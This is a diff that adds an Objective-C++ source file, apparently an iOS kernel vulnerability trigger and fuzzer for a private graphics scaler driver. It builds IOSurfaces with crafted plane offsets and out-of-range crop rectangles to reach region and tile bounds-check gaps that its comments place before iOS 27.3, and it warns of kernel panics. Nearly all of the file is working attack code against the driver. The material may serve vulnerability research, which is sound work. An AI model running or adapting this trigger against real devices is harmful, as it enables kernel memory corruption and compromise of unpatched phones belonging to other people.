@@ -1,0 +1,248 @@
+// scaler_trigger.mm
+//
+// iOS 27.0.1 / 27.2 AppleM2ScalerCSCDriver IOSurface region-validation probe.
+//
+// Purpose: exercise the pre-27.3 code paths that lack
+//   - offset-aware tile/metadata bounds checks in validateCompressedTileBuffers
+//   - validateBufferRegions (region offset + yOffset rows vs plane limit)
+//
+// The IOSurfaceAccelerator framework is private; it is loaded with dlopen so the
+// binary still links without private SDK headers.
+//
+// Run only on a device you own. Expect kernel panics while fuzzing.
+
+#import "scaler_trigger.h"
+#import <Foundation/Foundation.h>
+#import <IOSurface/IOSurface.h>
+#import <CoreFoundation/CoreFoundation.h>
+#import <CoreGraphics/CoreGraphics.h>
+#import <IOKit/IOKitLib.h>
+#import <dlfcn.h>
+#import <mach/mach.h>
+#import <unistd.h>
+#import <stdint.h>
+#import <stdio.h>
+#import <string.h>
+
+typedef struct __IOSurfaceAccelerator *IOSurfaceAcceleratorRef;
+
+typedef IOReturn (*IOSurfaceAcceleratorCreateFn)(CFAllocatorRef, CFDictionaryRef, IOSurfaceAcceleratorRef *);
+typedef IOReturn (*IOSurfaceAcceleratorTransformFn)(IOSurfaceAcceleratorRef, IOSurfaceRef, IOSurfaceRef,
+                                                     CFDictionaryRef, void *, void *, void *, uint32_t *);
+
+static IOSurfaceAcceleratorCreateFn gCreate = NULL;
+static IOSurfaceAcceleratorTransformFn gTransform = NULL;
+
+static BOOL load_accelerator(void) {
+    if (gCreate && gTransform) return YES;
+    void *h = dlopen("/System/Library/PrivateFrameworks/IOSurfaceAccelerator.framework/IOSurfaceAccelerator", RTLD_NOW);
+    if (!h) {
+        fprintf(stderr, "[-] dlopen IOSurfaceAccelerator: %s\n", dlerror());
+        return NO;
+    }
+    gCreate = (IOSurfaceAcceleratorCreateFn)dlsym(h, "IOSurfaceAcceleratorCreate");
+    gTransform = (IOSurfaceAcceleratorTransformFn)dlsym(h, "IOSurfaceAcceleratorTransformSurface");
+    if (!gCreate || !gTransform) {
+        fprintf(stderr, "[-] dlsym: create=%p transform=%p\n", gCreate, gTransform);
+        return NO;
+    }
+    return YES;
+}
+
+static IOSurfaceRef make_surface(uint32_t w, uint32_t h, uint32_t fmt, size_t alloc,
+                                 NSDictionary *extra_top, NSArray *plane_info) {
+    NSMutableDictionary *d = [NSMutableDictionary dictionary];
+    d[(__bridge id)kIOSurfaceWidth] = @(w);
+    d[(__bridge id)kIOSurfaceHeight] = @(h);
+    d[(__bridge id)kIOSurfaceBytesPerRow] = @(w * 4);
+    d[(__bridge id)kIOSurfaceAllocSize] = @(alloc);
+    d[(__bridge id)kIOSurfacePixelFormat] = @(fmt);
+    if (plane_info) d[(__bridge id)kIOSurfacePlaneInfo] = plane_info;
+    if (extra_top) [d addEntriesFromDictionary:extra_top];
+    IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)d);
+    if (!s) fprintf(stderr, "[-] IOSurfaceCreate failed w=%u h=%u fmt=%c%c%c%c alloc=%zu\n",
+                    w, h, (fmt >> 24) & 0xff, (fmt >> 16) & 0xff, (fmt >> 8) & 0xff, fmt & 0xff, alloc);
+    return s;
+}
+
+static NSDictionary *plane_dict(uint32_t w, uint32_t h, uint32_t bpr, uint64_t off, uint64_t size) {
+    return @{
+        (__bridge id)kIOSurfacePlaneWidth: @(w),
+        (__bridge id)kIOSurfacePlaneHeight: @(h),
+        (__bridge id)kIOSurfacePlaneBytesPerRow: @(bpr),
+        (__bridge id)kIOSurfacePlaneOffset: @(off),
+        (__bridge id)kIOSurfacePlaneSize: @(size),
+    };
+}
+
+// Crop-rectangle layout guesses. pCropRectangles is a raw pointer in the SPI, so
+// try the common packing variants.
+typedef struct { CGRect src; CGRect dst; } CropCGRect2;                 // 64 bytes
+typedef struct { uint32_t sx, sy, sw, sh, dx, dy, dw, dh; } CropU32_8;   // 32 bytes
+typedef struct { int64_t  sx, sy, sw, sh, dx, dy, dw, dh; } CropI64_8;   // 64 bytes
+typedef struct { uint32_t x, y, w, h; } CropU32_4;                       // 16 bytes
+
+static void mark_case(const char *tag, const char *layout, int64_t off,
+                      uint32_t alloc, uint32_t bpr, uint32_t rows) {
+    @autoreleasepool {
+        NSArray *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
+        if (docs.count == 0) return;
+        NSString *path = [docs[0] stringByAppendingPathComponent:@"last_case.txt"];
+        FILE *f = fopen(path.fileSystemRepresentation, "w");
+        if (!f) return;
+        fprintf(f, "%s %s off=0x%llx alloc=0x%x bpr=0x%x rows=%u\n",
+                tag, layout, (unsigned long long)off, alloc, bpr, rows);
+        fflush(f);
+        fsync(fileno(f));
+        fclose(f);
+    }
+}
+
+static void log_case(const char *tag, const char *layout, int64_t off, uint32_t alloc,
+                     uint32_t bpr, uint32_t mb_rows, IOReturn kr, uint32_t cmd) {
+    fprintf(stderr, "[case] %s layout=%s off=0x%llx alloc=0x%x bpr=0x%x rows=%u -> kr=0x%x cmd=%u\n",
+            tag, layout, (unsigned long long)off, alloc, bpr, mb_rows, kr, cmd);
+    fflush(stderr);
+}
+
+static IOReturn call_transform(IOSurfaceAcceleratorRef acc, IOSurfaceRef src, IOSurfaceRef dst,
+                               void *crop, uint32_t *cmd) {
+    NSDictionary *opts = @{};
+    return gTransform(acc, src, dst, (__bridge CFDictionaryRef)opts, crop, NULL, NULL, cmd);
+}
+
+static IOReturn call_transform_safe(IOSurfaceAcceleratorRef acc, IOSurfaceRef src, IOSurfaceRef dst,
+                                    uint32_t *cmd) {
+    CropU32_8 crop = { 0, 0, 32, 32, 0, 0, 16, 16 };
+    mark_case("safe", "u32_8", 0, 0, 0, 0);
+    return call_transform(acc, src, dst, &crop, cmd);
+}
+
+static void probe_crop_offsets(IOSurfaceAcceleratorRef acc, IOSurfaceRef src, IOSurfaceRef dst) {
+    const int64_t offsets[] = { 0, 0x40, 0x100, 0x1000, 0x100000, 0x7fffffff };
+    uint32_t cmd = 0;
+
+    for (size_t i = 0; i < sizeof(offsets)/sizeof(offsets[0]); i++) {
+        int64_t o = offsets[i];
+
+        CropCGRect2 a;
+        a.src = CGRectMake(0, (CGFloat)o, 32, 32);
+        a.dst = CGRectMake(0, 0, 16, 16);
+        mark_case("crop", "CGRect2 src.y", o, 0, 0, 0);
+        IOReturn kr = call_transform(acc, src, dst, &a, &cmd);
+        log_case("crop", "CGRect2 src.y", o, 0, 0, 0, kr, cmd);
+
+        CropU32_8 b = { 0, (uint32_t)o, 32, 32, 0, 0, 16, 16 };
+        mark_case("crop", "u32_8 sy", o, 0, 0, 0);
+        kr = call_transform(acc, src, dst, &b, &cmd);
+        log_case("crop", "u32_8 sy", o, 0, 0, 0, kr, cmd);
+
+        CropI64_8 c = { 0, o, 32, 32, 0, 0, 16, 16 };
+        mark_case("crop", "i64_8 sy", o, 0, 0, 0);
+        kr = call_transform(acc, src, dst, &c, &cmd);
+        log_case("crop", "i64_8 sy", o, 0, 0, 0, kr, cmd);
+
+        CropU32_4 r[2] = { { 0, (uint32_t)o, 32, 32 }, { 0, 0, 16, 16 } };
+        mark_case("crop", "u32_4[2] y", o, 0, 0, 0);
+        kr = call_transform(acc, src, dst, r, &cmd);
+        log_case("crop", "u32_4[2] y", o, 0, 0, 0, kr, cmd);
+
+        CropU32_8 d = { 0, 0, 32, 32, 0, (uint32_t)o, 16, 16 };
+        mark_case("crop", "u32_8 dy", o, 0, 0, 0);
+        kr = call_transform(acc, src, dst, &d, &cmd);
+        log_case("crop", "u32_8 dy", o, 0, 0, 0, kr, cmd);
+    }
+}
+
+static void probe_tile_offsets(IOSurfaceAcceleratorRef acc, IOSurfaceRef src) {
+    const uint32_t allocs[]   = { 0x1000, 0x2000, 0x4000 };
+    const uint32_t bprs[]     = { 0x40, 0x100, 0x200 };
+    const uint32_t rows[]     = { 8, 16, 32 };
+    const uint64_t ends[]     = { 0, 0x100, 0x200, 0x400 };
+
+    for (size_t ai = 0; ai < sizeof(allocs)/sizeof(allocs[0]); ai++) {
+        for (size_t bi = 0; bi < sizeof(bprs)/sizeof(bprs[0]); bi++) {
+            for (size_t ri = 0; ri < sizeof(rows)/sizeof(rows[0]); ri++) {
+                uint32_t alloc = allocs[ai];
+                uint32_t bpr = bprs[bi];
+                uint32_t mb_rows = rows[ri];
+                uint64_t extent = (uint64_t)bpr * mb_rows;
+                // PlaneSize deliberately passes the old "size >= stride*rows" check.
+                uint64_t plane_size = extent;
+                for (size_t ei = 0; ei < sizeof(ends)/sizeof(ends[0]); ei++) {
+                    if (ends[ei] > alloc) continue;
+                    uint64_t tile_off = alloc - ends[ei];
+                    uint64_t meta_off = alloc - ends[ei];
+
+                    NSDictionary *plane = plane_dict(64, mb_rows, bpr, tile_off, plane_size);
+                    NSArray *planes = @[ plane ];
+
+                    // Try the private compression/address-format spellings seen in the kext.
+                    NSArray *extras = @[
+                        @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatTiled" },
+                        @{ @"IOSurfaceAddressFormat": @1 },
+                        @{ @"kIOSurfaceAddressFormatTiled": @YES },
+                        @{ @"IOSurfaceCompressionType": @"kIOSurfaceCompressionTypeAGX" },
+                        @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatTiled",
+                           @"IOSurfaceCompressionType": @"kIOSurfaceCompressionTypeAGX" },
+                        @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatInterchangeTiled",
+                           @"IOSurfaceCompressionType": @"kIOSurfaceCompressionTypeInterchange" },
+                    ];
+
+                    for (size_t xi = 0; xi < [extras count]; xi++) {
+                        IOSurfaceRef dst = make_surface(64, mb_rows, 'BGRA', alloc, extras[xi], planes);
+                        if (!dst) continue;
+                        uint32_t cmd = 0;
+                        CropU32_8 crop = { 0, 0, 64, mb_rows, 0, 0, 32, 16 };
+                        mark_case("tile", "compressed-plane", (int64_t)tile_off, alloc, bpr, mb_rows);
+                        IOReturn kr = call_transform(acc, src, dst, &crop, &cmd);
+                        log_case("tile", "compressed-plane", (int64_t)tile_off, alloc, bpr, mb_rows, kr, cmd);
+                        (void)meta_off;
+                        CFRelease(dst);
+                    }
+                }
+            }
+        }
+    }
+}
+
+int run_scaler_probe(int full) {
+    if (!load_accelerator()) return -1;
+
+    IOSurfaceAcceleratorRef acc = NULL;
+    IOReturn kr = gCreate(kCFAllocatorDefault, NULL, &acc);
+    if (kr != kIOReturnSuccess || !acc) {
+        fprintf(stderr, "[-] IOSurfaceAcceleratorCreate: 0x%x\n", kr);
+        return -1;
+    }
+
+    // Normal BGRA source/destination for the crop-rectangle vector.
+    IOSurfaceRef src = make_surface(64, 64, 'BGRA', 64 * 64 * 4, nil, nil);
+    IOSurfaceRef dst = make_surface(32, 32, 'BGRA', 32 * 32 * 4, nil, nil);
+    if (!src || !dst) {
+        fprintf(stderr, "[-] base surface create failed\n");
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        return -1;
+    }
+
+    if (!full) {
+        uint32_t cmd = 0;
+        IOReturn safe = call_transform_safe(acc, src, dst, &cmd);
+        log_case("safe", "u32_8", 0, 0, 0, 0, safe, cmd);
+        CFRelease(src);
+        CFRelease(dst);
+        return (safe == kIOReturnSuccess) ? 0 : -1;
+    }
+
+    fprintf(stderr, "[*] starting crop-offset probe\n");
+    probe_crop_offsets(acc, src, dst);
+
+    fprintf(stderr, "[*] starting tile-offset probe\n");
+    probe_tile_offsets(acc, src);
+
+    CFRelease(src);
+    CFRelease(dst);
+    fprintf(stderr, "[*] done\n");
+    return 0;
+}
